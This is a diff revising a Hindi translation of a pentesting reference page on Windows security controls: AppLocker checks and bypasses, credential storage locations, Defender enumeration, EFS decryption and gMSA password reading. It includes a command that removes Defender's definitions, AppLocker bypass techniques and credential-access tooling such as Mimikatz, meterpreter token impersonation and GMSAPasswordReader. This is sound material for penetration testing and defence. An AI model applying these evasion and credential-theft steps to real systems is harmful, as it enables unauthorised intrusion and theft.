@@ -1,17 +1,17 @@
-# Windows सुरक्षा नियंत्रण
+# <span class="translation-source-anchor" id="windows-security-controls"></span>Windows सुरक्षा नियंत्रण
 
 {{#include ../banners/hacktricks-training.md}}
 
-## AppLocker नीति
+## <span class="translation-source-anchor" id="applocker-policy"></span>AppLocker नीति
 
-एप्लिकेशन whitelist उन स्वीकृत सॉफ़्टवेयर एप्लिकेशन या executables की सूची होती है, जिन्हें किसी सिस्टम पर मौजूद रहने और चलने की अनुमति होती है। इसका उद्देश्य वातावरण को हानिकारक malware और ऐसे अस्वीकृत सॉफ़्टवेयर से बचाना है, जो किसी संगठन की विशिष्ट व्यावसायिक ज़रूरतों के अनुरूप नहीं होते।
+एप्लिकेशन अनुमति-सूची स्वीकृत सॉफ़्टवेयर एप्लिकेशन या निष्पादन योग्य फ़ाइलों की एक सूची है, जिन्हें सिस्टम पर मौजूद रहने और चलने की अनुमति होती है। इसका उद्देश्य वातावरण को हानिकारक मैलवेयर और ऐसे अनधिकृत सॉफ़्टवेयर से सुरक्षित रखना है जो किसी संगठन की विशिष्ट व्यावसायिक आवश्यकताओं के अनुरूप नहीं होते।
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) Microsoft का **application whitelisting solution** है और सिस्टम administrators को इस पर नियंत्रण देता है कि **users कौन-से applications और files चला सकते हैं**। यह executables, scripts, Windows installer files, DLLs, packaged apps और packed app installers पर **बारीक नियंत्रण** प्रदान करता है।\
-संगठनों के लिए **cmd.exe और PowerShell.exe को block करना** और कुछ directories में write access रोकना आम है, **लेकिन इन सभी प्रतिबंधों को bypass किया जा सकता है**।
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) Microsoft का **एप्लिकेशन अनुमति-सूची समाधान** है और सिस्टम प्रशासकों को इस पर नियंत्रण देता है कि उपयोगकर्ता **कौन-से एप्लिकेशन और फ़ाइलें चला सकते हैं**। यह निष्पादन योग्य फ़ाइलों, स्क्रिप्ट, Windows इंस्टॉलर फ़ाइलों, DLL, पैकेज किए गए ऐप्स और पैकेज किए गए ऐप इंस्टॉलर पर **सूक्ष्म नियंत्रण** प्रदान करता है।\
+संगठनों में आम तौर पर **cmd.exe और PowerShell.exe को ब्लॉक** करना और कुछ निर्देशिकाओं में लिखने की पहुँच रोकना आम है, **लेकिन इन सभी उपायों को बायपास किया जा सकता है**।
 
-### जांच
+### <span class="translation-source-anchor" id="check"></span>जाँच
 
-देखें कि कौन-सी files/extensions blacklist या whitelist की गई हैं:
+जाँचें कि कौन-सी फ़ाइलें/एक्सटेंशन ब्लैकलिस्ट/व्हाइटलिस्ट में हैं:
 
 ```bash
 Get-ApplockerPolicy -Effective -xml
@@ -22,7 +22,7 @@ $a = Get-ApplockerPolicy -effective
 $a.rulecollections
 ```
 
-`Test-AppLockerPolicy` किसी विशिष्ट पहचान के लिए उम्मीदवार फ़ाइलों का AppLocker policy के विरुद्ध मूल्यांकन करता है। उस खाते की जाँच करें जिसका token payload चलाएगा, क्योंकि नियम उपयोगकर्ताओं या समूहों को लक्षित कर सकते हैं; नियमों से मेल खा सकने वाले path, hash और publisher metadata की जाँच के लिए `Get-AppLockerFileInformation` भी उपयोगी है।<sup>[[5]](#references)</sup>
+`Test-AppLockerPolicy` किसी विशिष्ट पहचान के लिए संभावित फ़ाइलों का AppLocker नीति के विरुद्ध मूल्यांकन करता है। उस खाते का परीक्षण करें जिसका टोकन पेलोड चलाएगा, क्योंकि नियम उपयोगकर्ताओं या समूहों को लक्षित कर सकते हैं; नियम जिन पथ, हैश और प्रकाशक मेटाडेटा से मेल खा सकते हैं, उनकी जाँच के लिए `Get-AppLockerFileInformation` भी उपयोगी है।<sup>[[5]](#references)</sup>
 
 ```powershell
 $policy = Get-AppLockerPolicy -Effective
@@ -31,7 +31,7 @@ Test-AppLockerPolicy -PolicyObject $policy -Path C:\Users\Public\payload.exe -Us
 Get-AppLockerFileInformation -Path C:\Users\Public\payload.exe | Format-List
 ```
 
-किसी denied test result को enforced block मानने से पहले, उस rule collection के **effective enforcement mode** और Application Identity service की जाँच करें। `AuditOnly` rules का मूल्यांकन करता है, लेकिन execution की अनुमति देता है, जबकि `NotConfigured` का अर्थ disabled नहीं होता, यदि उस collection में rules मौजूद हों।<sup>[[7]](#references)</sup> रुकी हुई `AppIDSvc` AppLocker enforcement को रोकती है।<sup>[[9]](#references)</sup> ये जाँचें वास्तविक bypass को ऐसी policy से अलग करती हैं जिसने file को कभी block ही नहीं किया।
+अस्वीकृत परीक्षण परिणाम को लागू ब्लॉक मानने से पहले, उस नियम संग्रह का **प्रभावी प्रवर्तन मोड** और Application Identity सेवा जाँचें। `AuditOnly` नियमों का मूल्यांकन करता है, लेकिन फिर भी निष्पादन की अनुमति देता है, जबकि `NotConfigured` उस संग्रह में नियम मौजूद होने पर अक्षम होने के समान नहीं है।<sup>[[7]](#references)</sup> रुकी हुई `AppIDSvc` AppLocker के प्रवर्तन को रोकती है।<sup>[[9]](#references)</sup> ये जाँचें वास्तविक बायपास और ऐसी नीति में अंतर बताती हैं जिसने फ़ाइल को कभी ब्लॉक ही नहीं किया।
 
 ```powershell
 (Get-AppLockerPolicy -Effective).RuleCollections | Select-Object CollectionType, EnforcementMode
@@ -39,15 +39,15 @@ Get-Service AppIDSvc
 Get-AppLockerFileInformation -EventLog -EventType Audited -Statistics
 ```
 
-नियंत्रित execution test के लिए, AppLocker event log की तुलना करें: **8003/8006** का अर्थ है कि audit mode में EXE/DLL या script/MSI को block किया गया होता; **8004/8007** का अर्थ है कि उसे वास्तव में block किया गया। intended execution path के समान file type और identity का परीक्षण करें।<sup>[[8]](#references)</sup>
+नियंत्रित निष्पादन परीक्षण के लिए AppLocker इवेंट लॉग की तुलना करें: **8003/8006** का अर्थ है कि ऑडिट मोड में EXE/DLL या स्क्रिप्ट/MSI को ब्लॉक किया गया होता; **8004/8007** का अर्थ है कि उसे वास्तव में ब्लॉक किया गया। इच्छित निष्पादन पथ के समान फ़ाइल प्रकार और पहचान से परीक्षण करें।<sup>[[8]](#references)</sup>
 
-इस registry path में AppLocker द्वारा लागू की गई configurations और policies होती हैं, जिससे system पर लागू मौजूदा rules की समीक्षा की जा सकती है:
+इस रजिस्ट्री पथ में AppLocker द्वारा लागू किए गए कॉन्फ़िगरेशन और नीतियाँ मौजूद हैं, जिससे सिस्टम पर लागू नियमों के मौजूदा सेट की समीक्षा की जा सकती है:
 
 - `HKLM\Software\Policies\Microsoft\Windows\SrpV2`
 
-### Bypass
+### <span class="translation-source-anchor" id="bypass"></span>बायपास
 
-- AppLocker Policy को bypass करने के लिए उपयोगी **Writable folders**: यदि AppLocker `C:\Windows\System32` या `C:\Windows` के अंदर किसी भी चीज़ को execute करने की अनुमति देता है, तो ऐसे **writable folders** मौजूद हैं जिनका उपयोग आप इसे **bypass** करने के लिए कर सकते हैं।
+- AppLocker नीति को बायपास करने के लिए उपयोगी **लिखने योग्य फ़ोल्डर** : यदि AppLocker `C:\Windows\System32` या `C:\Windows` के अंदर किसी भी चीज़ को चलाने की अनुमति देता है, तो ऐसे **लिखने योग्य फ़ोल्डर** मौजूद हैं जिनका उपयोग आप **इसे बायपास करने** के लिए कर सकते हैं।
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -56,47 +56,47 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- आमतौर पर **trusted** [**"LOLBAS's"**](https://lolbas-project.github.io/) binaries भी AppLocker को bypass करने में उपयोगी हो सकते हैं।
-- **खराब तरीके से लिखे गए rules को भी bypass किया जा सकता है**
-  - उदाहरण के लिए, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`** में, आप कहीं भी **`allowed` नाम का folder** बना सकते हैं और उसे अनुमति मिल जाएगी।
-  - Organizations अक्सर **`%System32%\WindowsPowerShell\v1.0\powershell.exe` executable को block करने** पर ध्यान देती हैं, लेकिन अन्य [**PowerShell executable locations**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations) को भूल जाती हैं, जैसे `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` या `PowerShell_ISE.exe`।
-- **DLL enforcement बहुत कम ही enabled होता है**, क्योंकि इससे system पर अतिरिक्त load पड़ सकता है और यह सुनिश्चित करने के लिए बहुत testing की ज़रूरत होती है कि कुछ भी खराब न हो। इसलिए, **backdoors के तौर पर DLLs का इस्तेमाल करने से AppLocker को bypass करने में मदद मिलेगी**।
-- किसी भी process में **Powershell** code **execute** करने और AppLocker को bypass करने के लिए [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) या [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) का इस्तेमाल कर सकते हैं। अधिक जानकारी के लिए देखें: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode).<sup>[[1]](#references)</sup>
+- आमतौर पर **विश्वसनीय** [**"LOLBAS's"**](https://lolbas-project.github.io/) बाइनरी भी AppLocker को बायपास करने में उपयोगी हो सकती हैं।
+- **खराब तरीके से लिखे गए नियमों को भी बायपास किया जा सकता है**
+  - उदाहरण के लिए, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, आप कहीं भी **`allowed` नाम का फ़ोल्डर बना सकते हैं** और उसे अनुमति मिल जाएगी।
+  - संगठन अक्सर **`%System32%\WindowsPowerShell\v1.0\powershell.exe` निष्पादन योग्य फ़ाइल को ब्लॉक करने** पर ध्यान देते हैं, लेकिन **अन्य** [**PowerShell निष्पादन योग्य फ़ाइलों के स्थान**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations) को भूल जाते हैं, जैसे `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` या `PowerShell_ISE.exe`।
+- सिस्टम पर पड़ने वाले अतिरिक्त भार और यह सुनिश्चित करने के लिए आवश्यक परीक्षण की मात्रा के कारण **DLL प्रवर्तन बहुत कम ही सक्षम किया जाता है**। इसलिए **DLL को बैकडोर के रूप में इस्तेमाल करने से AppLocker को बायपास करने में मदद मिलेगी**।
+- आप किसी भी प्रक्रिया में [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) या [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) का उपयोग करके **Powershell** कोड चला सकते हैं और AppLocker को बायपास कर सकते हैं। अधिक जानकारी के लिए देखें: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)।<sup>[[1]](#references)</sup>
 
-## Credentials Storage
+## <span class="translation-source-anchor" id="credentials-storage"></span>क्रेडेंशियल संग्रहण
 
-### Security Accounts Manager (SAM)
+### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>सिक्योरिटी अकाउंट्स मैनेजर (SAM)
 
-इस file में local credentials मौजूद होते हैं; passwords hashed होते हैं।
+इस फ़ाइल में स्थानीय क्रेडेंशियल मौजूद हैं; पासवर्ड हैश किए हुए हैं।
 
-### Local Security Authority (LSA) - LSASS
+### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>लोकल सिक्योरिटी अथॉरिटी (LSA) - LSASS
 
-Single Sign-On के कारण इस subsystem की **memory** में **credentials** (hashed) **save** रहते हैं।\
-**LSA** local **security policy** (password policy, users permissions...), **authentication**, **access tokens**... को administrate करता है।\
-LSA ही local login के लिए **SAM** file में दिए गए credentials को **check** करेगा और domain user को authenticate करने के लिए **domain controller** से **बात** करेगा।
+इस सबसिस्टम की **मेमोरी** में **क्रेडेंशियल** (हैश किए हुए) **सहेजे** जाते हैं, ताकि सिंगल साइन-ऑन संभव हो सके।\
+**LSA** स्थानीय **सुरक्षा नीति** (पासवर्ड नीति, उपयोगकर्ताओं की अनुमतियाँ...), **प्रमाणीकरण**, **एक्सेस टोकन** आदि का प्रबंधन करता है।\
+स्थानीय लॉगिन के लिए, दी गई क्रेडेंशियल की **जाँच** **SAM** फ़ाइल में करना और डोमेन उपयोगकर्ता को प्रमाणित करने के लिए **डोमेन कंट्रोलर** से **संपर्क** करना LSA का काम है।
 
-**Credentials**, **LSASS process** में **save** रहते हैं: Kerberos tickets, NT और LM hashes, आसानी से decrypt किए जा सकने वाले passwords।
+**क्रेडेंशियल** **LSASS प्रक्रिया** में **सहेजे** जाते हैं: Kerberos टिकट, NT और LM हैश, और आसानी से डिक्रिप्ट किए जा सकने वाले पासवर्ड।
 
-### LSA secrets
+### <span class="translation-source-anchor" id="lsa-secrets"></span>LSA सीक्रेट्स
 
-LSA कुछ credentials को disk पर save कर सकता है:
+LSA कुछ क्रेडेंशियल डिस्क पर सहेज सकता है:
 
-- Active Directory के computer account का password (unreachable domain controller)।
-- Windows services के accounts के passwords
-- Scheduled tasks के passwords
-- और भी (IIS applications के passwords...)
+- Active Directory के कंप्यूटर खाते का पासवर्ड (जब डोमेन कंट्रोलर उपलब्ध न हो)।
+- Windows सेवाओं के खातों के पासवर्ड
+- शेड्यूल किए गए कार्यों के पासवर्ड
+- अन्य (IIS एप्लिकेशन के पासवर्ड...)
 
 ### NTDS.dit
 
-यह Active Directory का database है। यह केवल Domain Controllers में मौजूद होता है।
+यह Active Directory का डेटाबेस है। यह केवल डोमेन कंट्रोलर पर मौजूद होता है।
 
-## Defender
+## <span class="translation-source-anchor" id="defender"></span>डिफेंडर
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) एक Antivirus है, जो Windows 10 और Windows 11 तथा Windows Server के versions में उपलब्ध है। यह **`WinPEAS`** जैसे आम pentesting tools को **block** करता है। हालांकि, इन **protections को bypass करने के तरीके** मौजूद हैं।
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) एक एंटीवायरस है, जो Windows 10 और Windows 11 तथा Windows Server के संस्करणों में उपलब्ध है। यह **`WinPEAS`** जैसे आम पेंटेस्टिंग टूल को **ब्लॉक** करता है। हालाँकि, इन **सुरक्षाओं को बायपास** करने के तरीके मौजूद हैं।
 
-### Check
+### <span class="translation-source-anchor" id="check-1"></span>जाँच
 
-**Defender** का **status** check करने के लिए, आप PS cmdlet **`Get-MpComputerStatus`** execute कर सकते हैं (यह जानने के लिए **`RealTimeProtectionEnabled`** की value check करें कि यह active है या नहीं):
+**Defender** की **स्थिति** जाँचने के लिए आप PS cmdlet **`Get-MpComputerStatus`** चला सकते हैं (यह जानने के लिए कि यह सक्रिय है या नहीं, **`RealTimeProtectionEnabled`** का मान देखें):
 
 <pre class="language-powershell"><code class="lang-powershell">PS C:\> Get-MpComputerStatus
 
@@ -115,7 +115,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-इसे enumerate करने के लिए आप यह भी run कर सकते हैं:
+इसकी गणना करने के लिए आप यह भी चला सकते हैं:
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -126,31 +126,31 @@ sc query windefend
 "C:\Program Files\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
 ```
 
-## Encrypted File System (EFS)
+## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>एन्क्रिप्टेड फ़ाइल सिस्टम (EFS)
 
-EFS **symmetric key** का उपयोग करके फ़ाइलों को encryption के ज़रिए सुरक्षित करता है। इस key को **File Encryption Key (FEK)** कहा जाता है। यह key उपयोगकर्ता की **public key** से encrypt की जाती है और फ़ाइल के NTFS `$EFS` metadata (`$LOGGED_UTILITY_STREAM`) में store होती है, किसी सामान्य `$DATA` alternate data stream में **नहीं**।<sup>[[10]](#references)</sup> Decryption की ज़रूरत होने पर, उपयोगकर्ता के digital certificate की संबंधित **private key**, FEK को unwrap करती है। कॉन्फ़िगर किए गए data recovery agent (DRA) के पास Data Recovery Field में FEK की एक अलग encrypted copy होती है।<sup>[[13]](#references)</sup>
+EFS फ़ाइलों को एन्क्रिप्शन के ज़रिए सुरक्षित करता है और इसके लिए **सममित कुंजी** का उपयोग करता है, जिसे **फ़ाइल एन्क्रिप्शन कुंजी (FEK)** कहा जाता है। यह कुंजी उपयोगकर्ता की **सार्वजनिक कुंजी** से एन्क्रिप्ट की जाती है और फ़ाइल के NTFS `$EFS` मेटाडेटा (`$LOGGED_UTILITY_STREAM`) में संग्रहीत होती है, किसी सामान्य `$DATA` वैकल्पिक डेटा स्ट्रीम में **नहीं**।<sup>[[10]](#references)</sup> जब डिक्रिप्शन की आवश्यकता होती है, उपयोगकर्ता के डिजिटल प्रमाणपत्र की संबंधित **निजी कुंजी** FEK को खोलती है। कॉन्फ़िगर किए गए डेटा रिकवरी एजेंट (DRA) के पास डेटा रिकवरी फ़ील्ड में FEK की एक अलग एन्क्रिप्टेड प्रति होती है।<sup>[[13]](#references)</sup>
 
-**उपयोगकर्ता की पहल के बिना decryption की स्थितियाँ**:
+**उपयोगकर्ता की पहल के बिना डिक्रिप्शन की स्थितियों** में शामिल हैं:
 
-- जब फ़ाइलों या folders को किसी non-EFS file system, जैसे [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), पर move किया जाता है, तो वे अपने-आप decrypt हो जाती हैं।
-- SMB/CIFS protocol के ज़रिए network पर भेजी जाने से पहले encrypted फ़ाइलें decrypt हो जाती हैं।
+- जब फ़ाइलों या फ़ोल्डरों को किसी गैर-EFS फ़ाइल सिस्टम, जैसे [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), पर ले जाया जाता है, तो वे अपने-आप डिक्रिप्ट हो जाते हैं।
+- SMB/CIFS प्रोटोकॉल के ज़रिए नेटवर्क पर भेजी जाने वाली एन्क्रिप्टेड फ़ाइलें, प्रसारण से पहले डिक्रिप्ट हो जाती हैं।
 
-यह encryption method, फ़ाइल के owner को encrypted फ़ाइलों तक **transparent access** देता है। हालाँकि, केवल owner का password बदलकर log in करने से decryption नहीं हो पाएगा।
+यह एन्क्रिप्शन विधि फ़ाइल के स्वामी को एन्क्रिप्टेड फ़ाइलों तक **पारदर्शी पहुँच** देती है। हालाँकि, केवल स्वामी का पासवर्ड बदलकर लॉग इन करने से डिक्रिप्शन संभव नहीं होगा।
 
 **मुख्य बातें**:
 
-- EFS एक symmetric FEK का उपयोग करता है, जिसे उपयोगकर्ता की public key से encrypt किया जाता है।
-- FEK तक पहुँचने के लिए decryption में उपयोगकर्ता की private key का इस्तेमाल होता है।
-- कुछ स्थितियों में, जैसे FAT32 पर copy करने या network transmission के दौरान, अपने-आप decryption होता है।
-- Encrypted फ़ाइलें owner के लिए बिना किसी अतिरिक्त कदम के उपलब्ध होती हैं।
+- EFS एक सममित FEK का उपयोग करता है, जिसे उपयोगकर्ता की सार्वजनिक कुंजी से एन्क्रिप्ट किया जाता है।
+- FEK तक पहुँचने के लिए डिक्रिप्शन में उपयोगकर्ता की निजी कुंजी का उपयोग होता है।
+- कुछ खास स्थितियों में, जैसे FAT32 पर कॉपी करने या नेटवर्क पर भेजने के दौरान, अपने-आप डिक्रिप्शन होता है।
+- स्वामी बिना किसी अतिरिक्त चरण के एन्क्रिप्टेड फ़ाइलों तक पहुँच सकता है।
 
-### EFS info जाँचें
+### <span class="translation-source-anchor" id="check-efs-info"></span>EFS की जानकारी जाँचें
 
-`%APPDATA%\Microsoft\Protect` देखकर EFS के उपयोग का अनुमान न लगाएँ: इसमें Windows की कई सुविधाओं के DPAPI master keys store होते हैं।<sup>[[19]](#references)</sup> इसके बजाय, `cipher /c "C:\path\file"` से किसी encrypted फ़ाइल की जाँच करें; यह उसके user और recovery certificates की सूची दिखाता है। `cipher /e` और `cipher /d` उस principal के लिए फ़ाइलों को encrypt और decrypt करते हैं जिसके पास matching private key हो।<sup>[[11]](#references)</sup>
+`%APPDATA%\Microsoft\Protect` के आधार पर EFS के उपयोग का अनुमान न लगाएँ: इसमें Windows की कई सुविधाओं के लिए DPAPI मास्टर कुंजियाँ होती हैं।<sup>[[19]](#references)</sup> इसके बजाय, उपयोगकर्ता और रिकवरी प्रमाणपत्रों की सूची देखने के लिए एन्क्रिप्टेड फ़ाइल की जाँच `cipher /c "C:\path\file"` से करें। `cipher /e` और `cipher /d` उन प्रिंसिपल के लिए फ़ाइलों को एन्क्रिप्ट और डिक्रिप्ट करते हैं जिनके पास मेल खाती निजी कुंजी है।<sup>[[11]](#references)</sup>
 
-### EFS फ़ाइलें decrypt करना
+### <span class="translation-source-anchor" id="decrypting-efs-files"></span>EFS फ़ाइलों को डिक्रिप्ट करना
 
-अगर `cipher /c` में recovery certificate दिखता है और आपके पास PFX में उसकी **matching DRA private key** है, तो उस PFX को मौजूदा user के certificate store में import करें और फिर फ़ाइल decrypt करें।<sup>[[11]](#references)[[12]](#references)</sup> नया बनाया गया DRA certificate पुरानी फ़ाइलों को decrypt नहीं कर सकता: फ़ाइल encrypt किए जाने के समय उसकी public key शामिल होनी चाहिए थी। NTFS ACL access या account password reset करने से अकेले आवश्यक private key नहीं मिलती।<sup>[[13]](#references)</sup>
+अगर `cipher /c` में रिकवरी प्रमाणपत्र सूचीबद्ध है और आपके पास PFX में उसकी **मेल खाती DRA निजी कुंजी** है, तो उस PFX को वर्तमान उपयोगकर्ता के प्रमाणपत्र स्टोर में आयात करें, फिर फ़ाइल को डिक्रिप्ट करें।<sup>[[11]](#references)[[12]](#references)</sup> नया बनाया गया DRA प्रमाणपत्र पुरानी फ़ाइलों को डिक्रिप्ट नहीं कर सकता: फ़ाइल एन्क्रिप्ट किए जाने के समय उसकी सार्वजनिक कुंजी शामिल होनी चाहिए थी। केवल NTFS ACL पहुँच या खाते का पासवर्ड रीसेट करने से आवश्यक निजी कुंजी नहीं मिलती।<sup>[[13]](#references)</sup>
 
 ```cmd
 cipher /c "C:\path\file"
@@ -158,89 +158,89 @@ certutil -user -importPFX My recovery.pfx
 cipher /d "C:\path\file"
 ```
 
-#### SYSTEM अथॉरिटी होना
+#### <span class="translation-source-anchor" id="being-authority-system"></span>Authority System बनना
 
-इस तरीके के लिए ज़रूरी है कि **victim user** होस्ट पर कोई **process** **चल रहा** हो। अगर ऐसा है, तो `meterpreter` session से आप उस user के process token का impersonation कर सकते हैं (`incognito` से `impersonate_token`)। इसके बजाय, आप user के process में `migrate` कर सकते हैं।
+इस तरीके के लिए ज़रूरी है कि **पीड़ित उपयोगकर्ता** होस्ट पर कोई **प्रक्रिया** **चला रहा हो**। ऐसा होने पर, `meterpreter` सत्र से आप उपयोगकर्ता के प्रोसेस टोकन का प्रतिरूपण कर सकते हैं (`incognito` से `impersonate_token`)। वैकल्पिक रूप से, आप उपयोगकर्ता की प्रक्रिया में `migrate` कर सकते हैं।
 
-#### User का Password जानना
+#### <span class="translation-source-anchor" id="knowing-the-users-password"></span>उपयोगकर्ता का पासवर्ड जानना
 
-Mimikatz user का certificate और private key import कर सकता है, फिर उनका इस्तेमाल EFS-protected files को decrypt करने के लिए कर सकता है।<sup>[[2]](#references)</sup>
+Mimikatz उपयोगकर्ता का प्रमाणपत्र और निजी कुंजी आयात कर सकता है, फिर EFS-सुरक्षित फ़ाइलों को डिक्रिप्ट करने के लिए उनका उपयोग कर सकता है।<sup>[[2]](#references)</sup>
 
 {{#ref}}
 https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files
 {{#endref}}
 
-## Group Managed Service Accounts (gMSA)
+## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>समूह-प्रबंधित सेवा खाते (gMSA)
 
-Microsoft ने IT infrastructures में service accounts का प्रबंधन आसान बनाने के लिए **Group Managed Service Accounts (gMSA)** विकसित किए। पारंपरिक service accounts के विपरीत, जिनमें अक्सर "**Password never expire**" setting enabled होती है, gMSA अधिक सुरक्षित और आसानी से प्रबंधित होने वाला समाधान देते हैं:
+Microsoft ने IT इन्फ्रास्ट्रक्चर में सेवा खातों के प्रबंधन को सरल बनाने के लिए **समूह-प्रबंधित सेवा खाते (gMSA)** विकसित किए। पारंपरिक सेवा खातों के विपरीत, जिनमें अक्सर "**पासवर्ड कभी समाप्त न हो**" सेटिंग सक्षम होती है, gMSA अधिक सुरक्षित और प्रबंधनीय समाधान प्रदान करते हैं:
 
-- **Automatic Password Management**: gMSA एक जटिल, 240-byte password इस्तेमाल करते हैं, जो सामान्यतः हर 30 दिनों में rotate होता है। Domain controllers इसे KDS key material से derive करते हैं, जिससे password को manually update करने की ज़रूरत नहीं रहती।<sup>[[16]](#references)[[20]](#references)</sup>
-- **Enhanced Security**: ये accounts lockout से अप्रभावित रहते हैं और interactive logins के लिए इस्तेमाल नहीं किए जा सकते, जिससे इनकी सुरक्षा बेहतर होती है।
-- **Multiple Host Support**: gMSA को कई hosts पर साझा किया जा सकता है, जिससे ये कई servers पर चलने वाली services के लिए आदर्श हैं।
-- **Scheduled Task Capability**: managed service accounts के विपरीत, gMSA scheduled tasks चलाने का समर्थन करते हैं।
-- **Simplified SPN Management**: computer के sAMaccount details या DNS name में बदलाव होने पर system Service Principal Name (SPN) को अपने-आप update करता है, जिससे SPN प्रबंधन आसान हो जाता है।
+- **स्वचालित पासवर्ड प्रबंधन**: gMSA एक जटिल, 240-बाइट पासवर्ड का उपयोग करते हैं, जो सामान्यतः हर 30 दिन में बदलता है। डोमेन नियंत्रक KDS कुंजी सामग्री का उपयोग करके इसे प्राप्त करते हैं, जिससे पासवर्ड को मैन्युअल रूप से अपडेट करने की आवश्यकता नहीं रहती।<sup>[[16]](#references)[[20]](#references)</sup>
+- **बेहतर सुरक्षा**: इन खातों को लॉक नहीं किया जा सकता और इनका उपयोग इंटरैक्टिव लॉगिन के लिए नहीं किया जा सकता, जिससे उनकी सुरक्षा बढ़ती है।
+- **एकाधिक होस्ट का समर्थन**: gMSA को कई होस्ट के बीच साझा किया जा सकता है, इसलिए वे कई सर्वरों पर चलने वाली सेवाओं के लिए आदर्श हैं।
+- **शेड्यूल किए गए कार्यों की क्षमता**: प्रबंधित सेवा खातों के विपरीत, gMSA शेड्यूल किए गए कार्य चलाने का समर्थन करते हैं।
+- **SPN प्रबंधन को सरल बनाना**: कंप्यूटर के sAMaccount विवरण या DNS नाम में बदलाव होने पर सिस्टम सेवा प्रिंसिपल नाम (SPN) को स्वचालित रूप से अपडेट करता है, जिससे SPN प्रबंधन सरल हो जाता है।
 
-Domain controller, KDS से derive किए गए password material से LDAP attribute _**msDS-ManagedPassword**_ को read के दौरान बनाता है; यह value अलग से stored password नहीं होती। यह सामान्यतः हर 30 दिनों में बदलती है।<sup>[[20]](#references)</sup> लौटाया गया [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) **encrypted password नहीं है**: इसके `CurrentPassword` field में cleartext password होता है।<sup>[[14]](#references)</sup> Access की जाँच `msDS-GroupMSAMembership` के आधार पर होती है, इसलिए retrieval rights दिए गए सभी principals दायरे में आते हैं—सिर्फ administrators या service hosts नहीं।<sup>[[15]](#references)</sup> LDAP connection में confidentiality होनी चाहिए, उदाहरण के लिए LDAPS या SASL sealing के ज़रिए।<sup>[[20]](#references)</sup>
+डोमेन नियंत्रक, KDS से प्राप्त पासवर्ड सामग्री के आधार पर, पढ़ने के अनुरोध पर LDAP विशेषता _**msDS-ManagedPassword**_ तैयार करता है; यह मान अलग से संग्रहीत पासवर्ड नहीं है। यह सामान्यतः हर 30 दिन में बदलता है।<sup>[[20]](#references)</sup> लौटाया गया [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) **एन्क्रिप्ट किया हुआ पासवर्ड नहीं** है: इसके `CurrentPassword` फ़ील्ड में स्पष्ट-पाठ पासवर्ड होता है।<sup>[[14]](#references)</sup> पहुँच की जाँच `msDS-GroupMSAMembership` के आधार पर की जाती है, इसलिए पुनर्प्राप्ति की अनुमति दिया गया कोई भी प्रिंसिपल इसके दायरे में आता है, सिर्फ़ व्यवस्थापक या सेवा होस्ट ही नहीं।<sup>[[15]](#references)</sup> LDAP कनेक्शन को गोपनीयता सुनिश्चित करनी चाहिए, उदाहरण के लिए LDAPS या SASL sealing के माध्यम से।<sup>[[20]](#references)</sup>
 
-KDS root-key exposure के बाद offline password derivation के लिए, [Golden gMSA/dMSA](active-directory-methodology/golden-dmsa-gmsa.md) देखें।
+KDS रूट-कुंजी उजागर होने के बाद ऑफ़लाइन पासवर्ड प्राप्त करने के लिए, [Golden gMSA/dMSA](active-directory-methodology/golden-dmsa-gmsa.md) देखें।
 
 ![https://cube0x0.github.io/Relaying-for-gMSA/](../images/asd1.png)<sup>[[3]](#references)</sup>
 
-आप यह password [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)** से पढ़ सकते हैं:**
+आप यह पासवर्ड [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)**:** से पढ़ सकते हैं
 
 ```
 /GMSAPasswordReader --AccountName jkohler
 ```
 
-[**इस पोस्ट में अधिक जानकारी देखें**](https://cube0x0.github.io/Relaying-for-gMSA/)<sup>[[3]](#references)</sup>
+[**इस पोस्ट में अधिक जानकारी पाएँ**](https://cube0x0.github.io/Relaying-for-gMSA/)<sup>[[3]](#references)</sup>
 
